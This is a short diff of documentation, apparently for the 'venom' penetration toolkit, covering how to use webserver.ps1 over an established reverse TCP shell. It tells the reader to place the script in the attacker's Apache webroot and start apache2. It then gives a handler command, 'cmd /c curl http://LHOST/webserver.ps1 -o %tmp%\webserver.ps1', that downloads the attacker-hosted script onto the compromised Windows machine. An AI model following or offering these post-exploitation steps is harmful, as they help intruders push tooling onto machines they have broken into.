@@ -34,7 +34,8 @@
    The follow 4 steps describes how to use webserver.ps1 on venom reverse tcp shell's<br /><br />
 
    1º - Place this cmdlet in attacker machine apache2 webroot<br />
-        **execute:** `cp venom/aux/webserver.ps1 /var/www/html/webserver.ps1`<br /><br />
+        **execute:** `cp venom/aux/webserver.ps1 /var/www/html/webserver.ps1`<br />
+        **execute:** `service apache2 start` <= venom auto-starts apache2 for you.<br /><br />
 
    2º - Then upload the webserver using the reverse tcp shell prompt (handler)<br />
         **execute:** `cmd /c curl http://LHOST/webserver.ps1 -o %tmp%\webserver.ps1`<br /><br />
